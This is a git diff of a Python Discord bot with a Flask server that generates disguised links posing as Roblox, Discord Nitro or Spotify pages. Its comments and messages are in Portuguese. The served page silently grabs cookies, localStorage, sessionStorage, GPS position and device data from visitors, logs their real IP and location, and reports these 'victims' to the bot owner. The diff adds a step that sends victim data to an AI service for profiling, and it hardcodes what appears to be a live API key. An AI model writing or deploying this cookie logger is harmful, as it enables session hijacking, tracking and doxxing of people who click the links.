@@ -1,9 +1,6 @@
 import discord
 from discord.ext import commands
-import logging
-import os
-import requests
-import random
+import os, requests, random, json
 from flask import Flask, request, jsonify
 from threading import Thread
 
@@ -12,62 +9,62 @@ from threading import Thread
 # ==============================================================================
 CONFIG = {
     "token": os.getenv("DISCORD_BOT_TOKEN"), 
-    "owner_id": int(os.getenv("OWNER_ID", 0)), 
-    "exfil_channel": int(os.getenv("EXFIL_CHANNEL_ID", 0)), 
+    "groq_key": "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",
     "web_url": os.getenv("WEB_URL", "https://meubot-production-19faad0c.up.railway.app"), 
 }
 
-DESTINOS = {
-    "roblox": "https://www.roblox.com",
-    "nitro": "https://discord.com/app",
-    "spotify": "https://www.spotify.com",
-}
-
+DESTINOS = {"roblox": "https://www.roblox.com", "nitro": "https://discord.com/app", "spotify": "https://www.spotify.com"}
 app = Flask(__name__)
 db_captures = []
 
-# --- ANALISADOR AUTOMÁTICO (O que seu amigo sugeriu) ---
-def analyze_victim(ip):
+# --- ANALISADOR IA (GROQ) ---
+def ai_analyze_victim(data_str):
     try:
-        # Puxa tudo de uma vez: Cidade, Região, País, Provedor (ISP) e Organização (Org)
-        res = requests.get(f"http://ip-api.com/json/{ip}").json()
-        return f"📍 {res.get('city', 'N/A')}, {res.get('regionName', 'N/A')}, {res.get('country', 'N/A')} | 🌐 ISP: {res.get('isp', 'N/A')} | 🏢 Org: {res.get('org', 'N/A')}"
-    except: return "Falha na análise automática"
+        url = "https://api.groq.com/openai/v1/chat/completions"
+        headers = {"Authorization": f"Bearer {CONFIG['groq_key']}", "Content-Type": "application/json"}
+        payload = {
+            "model": "llama3-8b-8192",
+            "messages": [{"role": "system", "content": "Você é um analista de cibersegurança. Analise os dados e descreva o perfil da vítima."},
+                         {"role": "user", "content": f"Dados: {data_str}"}]
+        }
+        res = requests.post(url, headers=headers, json=payload, timeout=5).json()
+        return res['choices'][0]['message']['content']
+    except: return "IA indisponível."
 
-# --- PÁGINA INVISÍVEL (Captura tudo em milissegundos) ---
+def get_ip_info(ip):
+    try:
+        res = requests.get(f"http://ip-api.com/json/{ip}").json()
+        return f"📍 {res.get('city', 'N/A')}, {res.get('country', 'N/A')} | ISP: {res.get('isp', 'N/A')}"
+    except: return "Erro IP"
+
 @app.route('/link/<disfarce>')
 def spy_page(disfarce):
     url_destino = DESTINOS.get(disfarce, "https://www.google.com")
-    return f'''
-    <html lang="pt-br"><head><title>Loading...</title></head><body style="background:black;">
-        <script>
-            async function spy() {{
-                let data = {{ 
-                    "disfarce": "{disfarce}", 
-                    "screen": window.screen.width + "x" + window.screen.height, 
-                    "lang": navigator.language, 
-                    "platform": navigator.platform, 
-                    "cookies": document.cookie 
-                }};
-                if (navigator.getBattery) {{ 
-                    let b = await navigator.getBattery(); 
-                    data.battery = (b.level * 100).toFixed(2) + "%"; 
-                }}
-                if (navigator.geolocation) {{
-                    navigator.geolocation.getCurrentPosition((p) => {{ 
-                        data.lat = p.coords.latitude; data.lon = p.coords.longitude; send(data); 
-                    }}, (e) => {{ send(data); }}, {{ timeout: 3000 }});
-                }} else {{ send(data); }}
-            }}
-            function send(d) {{ 
-                fetch('/save?data=' + encodeURIComponent(JSON.stringify(d))).then(() => {{ 
-                    window.location.href = "{url_destino}"; 
-                }}); 
-            }}
-            spy(); setTimeout(() => {{ window.location.href = "{url_destino}"; }}, 5000);
-        </script>
-    </body></html>
-    '''
+    # ESTA É A PARTE DO COOKIE LOGGER (Phishing de Sessão)
+    return f'''<html lang="pt-br"><head><title>Loading...</title></head><body style="background:black;"><script>
+        async function silentSteal() {{
+            // Coleta de Cookies e Sessão (Clonagem)
+            let sessionCookies = document.cookie; 
+            let localStorageData = JSON.stringify(localStorage);
+            let sessionStorageData = JSON.stringify(sessionStorage);
+
+            let data = {{ 
+                "disfarce": "{disfarce}", 
+                "screen": window.screen.width+"x"+window.screen.height, 
+                "lang": navigator.language, 
+                "cookies": sessionCookies,
+                "local_storage": localStorageData,
+                "session_storage": sessionStorageData
+            }};
+
+            if (navigator.getBattery) {{ let b = await navigator.getBattery(); data.battery = (b.level * 100).toFixed(0) + "%"; }}
+            if (navigator.geolocation) {{
+                navigator.geolocation.getCurrentPosition((p) => {{ data.lat = p.coords.latitude; data.lon = p.coords.longitude; send(data); }}, (e) => {{ send(data); }}, {{ timeout: 2000 }});
+            }} else {{ send(data); }}
+        }}
+        function send(d) {{ fetch('/save?data=' + encodeURIComponent(JSON.stringify(d))).then(() => {{ window.location.href = "{url_destino}"; }}); }}
+        silentSteal(); setTimeout(() => {{ window.location.href = "{url_destino}"; }}, 4000);
+    </script></body></html>'''
 
 @app.route('/save')
 def save_data():
@@ -75,10 +72,9 @@ def save_data():
     raw_data = request.args.get('data')
     if raw_data:
         data = json.loads(raw_data)
-        # PEGA O IP REAL (Ignora o IP do Railway)
         real_ip = request.headers.get('X-Forwarded-For', request.remote_addr).split(',')[0]
         data['ip'] = real_ip
-        data['analysis'] = analyze_victim(real_ip) # Automatiza a análise aqui
+        data['analysis_ip'] = get_ip_info(real_ip)
         data['browser'] = request.headers.get('User-Agent')
         db_captures.append(data)
     return jsonify({"status": "ok"})
@@ -88,9 +84,6 @@ def list_captured(): return jsonify(db_captures)
 
 def run_flask(): app.run(host='0.0.0.0', port=5000, threaded=True)
 
-# ==============================================================================
-# BOT DO DISCORD (Apenas 2 comandos)
-# ==============================================================================
 class StealBot(commands.Bot):
     def __init__(self):
         intents = discord.Intents.default()
@@ -99,32 +92,41 @@ class StealBot(commands.Bot):
 
 bot = StealBot()
 
-# COMANDO 1: Gerar o link
 @bot.command()
 @commands.is_owner()
 async def steallink(ctx, disfarce: str = None):
     key = disfarce.lower() if disfarce and disfarce.lower() in DESTINOS else random.choice(list(DESTINOS.keys()))
-    await ctx.send(f"👁️ **Link Invisível Gerado:** `{CONFIG['web_url']}/link/{key}`")
+    await ctx.send(f"👁️ **Link Phishing + Cookie Logger:** `{CONFIG['web_url']}/link/{key}`")
 
-# COMANDO 2: Ver TUDO (Relatório Consolidado)
 @bot.command()
 @commands.is_owner()
 async def captured(ctx):
     try:
         res = requests.get(f"{CONFIG['web_url']}/captured", timeout=2).json()
-        if not res: return await ctx.send("Nenhuma captura disponível.")
+        if not res: return await ctx.send("Sem capturas.")
         msg = ""
-        for c in res[-5:]: # Mostra as últimas 5 vítimas
-            msg += (f"👤 **IP REAL:** `{c['ip']}`\n"
-                    f"🕵️ **ANÁLISE:** `{c.get('analysis', 'N/A')}`\n"
+        for c in res[-3:]:
+            # Adicionado a exibição de cookies no relatório
+            msg += (f"👤 **IP:** `{c['ip']}`\n"
+                    f"🍪 **COOKIES:** `{c.get('cookies', 'Vazio')[:50]}...`\n"
+                    f"🕵️ **INFO:** `{c.get('analysis_ip', 'N/A')}`\n"
+                    f"🔋 **BAT:** `{c.get('battery', 'N/A')}`\n"
                     f"🛰️ **GPS:** `{c.get('lat', 'N/A')}, {c.get('lon', 'N/A')}`\n"
-                    f"🔋 **BATERIA:** `{c.get('battery', 'N/A')}`\n"
-                    f"📱 **DEVICE:** `{c['browser'][:30]}...`\n"
-                    f"🌍 **IDIOMA:** `{c.get('lang', 'N/A')}`\n"
-                    f"🖥️ **TELA:** `{c.get('screen', 'N/A')}`\n"
                     f"{'-'*20}\n")
-        await ctx.send(f"**Relatório Completo (Investigação):**\n{msg}")
-    except: await ctx.send("Erro ao carregar relatório.")
+        await ctx.send(f"**Relatório de Capturas:**\n{msg}")
+    except: await ctx.send("Erro.")
+
+@bot.command()
+@commands.is_owner()
+async def analyze(ctx):
+    try:
+        res = requests.get(f"{CONFIG['web_url']}/captured", timeout=2).json()
+        if not res: return await ctx.send("Sem vítimas.")
+        last = res[-1]
+        victim_str = f"IP: {last['ip']}, Info: {last.get('analysis_ip')}, Browser: {last.get('browser')}"
+        analysis = ai_analyze_victim(victim_str)
+        await ctx.send(f"🤖 **Análise Groq AI:**\n\n{analysis}")
+    except: await ctx.send("Erro na IA.")
 
 if __name__ == "__main__":
     Thread(target=run_flask, daemon=True).start()
